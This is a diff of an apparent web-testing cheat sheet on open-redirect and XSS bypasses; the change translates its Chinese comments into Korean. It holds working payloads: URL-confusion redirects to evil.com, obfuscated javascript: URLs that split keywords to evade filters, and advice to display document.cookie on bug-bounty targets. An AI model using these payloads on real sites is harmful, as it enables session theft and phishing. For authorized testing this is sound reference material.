@@ -85,11 +85,11 @@ http://evil.com#@trusted.com        # fragment as authority
 http://evil.com?trusted.com         # query string confusion
 http://trusted.com%00@evil.com      # null byte truncation
 
-# Tab/newline/CR in URL (browser ignores whitespace, 拆开字面 javascript:):
+# URL의 Tab/newline/CR (브라우저는 공백을 무시하고, 리터럴 javascript:를 분리):
 java%09script:alert(1)
 java%0dscript:window[`ev`%2b`al`](window[`at`%2b`ob`](`ZG9jdW1lbnQud3JpdGUoYWxlcnQoMSkp`))
 java%0dscript:window[`ale`%2b`rt`](1)
-# %0d/%0a/%09 都能拆；%2b 是 +；反引号拼任意关键字（ev+al / at+ob / ale+rt）。先用拼 alert 探协议通不通；打 SRC 换 document.write(document.cookie) 或它的 Base64
+# %0d/%0a/%09 모두 분리 가능; %2b는 +; 백틱으로 임의 키워드 조합(ev+al / at+ob / ale+rt). 먼저 alert를 조합해 프로토콜이 통하는지 확인; SRC를 공격할 때는 document.write(document.cookie) 또는 그 Base64로 교체
 ```
 
 ---
@@ -139,8 +139,8 @@ When server follows redirects:
 □ Test userinfo bypass: ?url=https://trusted.com@evil.com
 □ Test backslash: ?url=/\evil.com
 □ Test JavaScript sink: ?url=javascript:alert(1) / ?backUrl=javascript%3Adocument.write(document.cookie)
-  （字面 javascript: 被拦时冒号改 %3A。证明用 document.write(document.cookie)，别只 alert(1)。
-  前端 location.href / <a href> 才执行；HTTP 302 的 Location 写 javascript: 浏览器通常不跑，那只是开放跳转不是 XSS）
+  (리터럴 javascript:가 차단되면 콜론을 %3A로 변경. 증명에는 document.write(document.cookie)를 사용하고, alert(1)만 쓰지 말 것.)
+  프런트엔드 location.href / <a href>에서만 실행됩니다. HTTP 302의 Location에 javascript:를 쓰면 브라우저는 보통 실행하지 않으며, 이는 단순한 오픈 리다이렉트이지 XSS가 아닙니다)
 □ Check OAuth flows for redirect_uri open redirect
 □ Verify if redirect preserves auth tokens in URL
 ```
